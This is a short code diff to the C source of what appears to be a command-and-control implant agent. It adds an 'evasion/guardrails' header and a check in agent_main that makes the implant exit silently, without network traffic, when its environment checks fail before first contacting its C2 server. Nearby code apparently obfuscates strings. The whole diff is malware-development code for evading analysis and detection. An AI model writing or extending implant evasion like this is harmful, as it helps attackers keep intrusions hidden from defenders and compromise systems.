@@ -19,6 +19,7 @@
 #include "parser.h"
 #include "package.h"
 #include "commands.h"
+#include "evasion/guardrails.h"
 #include "crypto.h"
 
 #ifdef HTTP_TRANSPORT
@@ -1097,6 +1098,18 @@ VOID agent_main(PINSTANCE inst) {
     // Register the dispatch table BEFORE any task can arrive (v1 pattern).
     register_commands(inst);
 
+    // P4-A guardrails: pre-flight environment checks before any C2 contact
+    // (v1 agent_main parity; guardrails.cc is ungated - each check compiles
+    // to nothing unless its INCLUDE_GUARDRAIL_* is on, and the master
+    // returns TRUE when nothing is enabled). Any enabled check failing ->
+    // silent exit, no network traffic.
+    {
+        xstr(_gr_tag, "[ES] Guardrails check failed, exiting silently");
+        if (!guardrails_check(inst)) {
+            DBG(inst, _gr_tag);
+            return;
+        }
+    }
 #ifdef HTTP_TRANSPORT
     // Initial checkin with retry: 6 attempts, 5s between failures.
     // If all fail, exit silently (no point looping with full sleep interval).
